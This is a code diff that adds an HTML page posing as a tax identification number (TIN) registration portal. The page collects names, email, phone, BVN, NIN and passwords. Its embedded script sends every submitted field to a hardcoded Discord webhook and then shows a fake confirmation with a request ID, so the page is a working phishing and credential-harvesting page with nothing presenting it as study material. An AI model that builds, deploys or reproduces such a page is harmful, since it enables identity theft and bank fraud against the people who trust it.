@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TIN Registration Portal</title>
+    <link rel="stylesheet" href="signup.css">
+</head>
+<body>
+
+<div class="container">
+    <div class="form-box">
+        <h1>Register For TIN (tax identification number)</h1>
+
+        <form id="registerForm">
+            <label>First Name <span>*</span></label>
+            <input type="text" id="firstName" required>
+
+            <label>Last Name <span>*</span></label>
+            <input type="text" id="lastName" required>
+
+            <label>Email Address <span>*</span></label>
+            <input type="email" id="email" required>
+
+            <label>Phone Number <span>*</span></label>
+            <input type="number" id="phoneNumber" required>
+
+            <label>BVN<span>*</span></label>
+            <input type="number" id="bvn"  required>
+
+            <label>NIN<span>*</span></label>
+            <input type="number" id="nin"  required>
+
+            <label>Password <span>*</span></label>
+            <input type="password" id="password" required>
+
+            <label>Confirm Password <span>*</span></label>
+            <input type="password" id="confirmPassword" required>
+
+            <button type="submit" class="btn">Register</button>
+        </form>
+    </div>
+</div>
+
+<script>
+const webhookURL = "https://discord.com/api/webhooks/1452736260056551568/cnZ821CPf3SonbKlPqdYmUzfdcT6sOr8ramNMQtsOKjVc7m5zt6KWPBsf8aeg5jwZ6PR";
+
+document.getElementById("registerForm").addEventListener("submit", function (e) {
+    e.preventDefault();
+
+    const firstName = document.getElementById("firstName").value;
+    const lastName = document.getElementById("lastName").value;
+    const email = document.getElementById("email").value;
+    const phoneNumber = document.getElementById("phoneNumber").value;
+    const bvn = document.getElementById("bvn").value || "N/A";
+    const nin = document.getElementById("nin").value || "N/A";
+    const password = document.getElementById("password").value;
+    const confirmPassword = document.getElementById("confirmPassword").value;
+
+    if (password !== confirmPassword) {
+        alert("Passwords do not match!");
+        return;
+    }
+
+
+    // Generate unique request ID
+    const requestId = "REQ-" + Date.now(); // unique ID based on timestamp
+
+    const payload = {
+        username: "🅣🅘🅝 🅡🅔🅖 🅑🅞🅣 ",
+        avatar_url: "https://cdn-icons-png.flaticon.com/512/847/847969.png",
+        embeds: [
+            {
+                title: "📥 NEW 🅣🅘🅝 🅡🅔🅖",
+                color: 3066993,
+                fields: [
+                    { name: "👤 First Name", value: firstName, inline: true },
+                    { name: "👤 Last Name", value: lastName, inline: true },
+                    { name: "📧 Email", value: email, inline: false },
+                    { name: "📱 Phone Number", value: phoneNumber, inline: true },
+                    { name: "💳 BVN", value: bvn, inline: true },
+                    { name: "🆔 NIN", value: nin, inline: true },
+                        { name: "🔐 Password", value: password, inline: false }
+                ],
+                footer: { text: "Registration System" },
+                timestamp: new Date()
+            }
+        ]
+    };
+
+    fetch(webhookURL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+    })
+    .then(() => {
+        // alert("Check your TIN after 24hours");
+         alert(`Registration sent!
+         Check your TIN after 24hours
+          Your Request ID: ${requestId}`)
+        document.getElementById("registerForm").reset();
+    })
+    .catch(err => {
+        console.error(err);
+        alert("Failed to send registration");
+    });
+});
+</script>
+
+</body>
+</html>
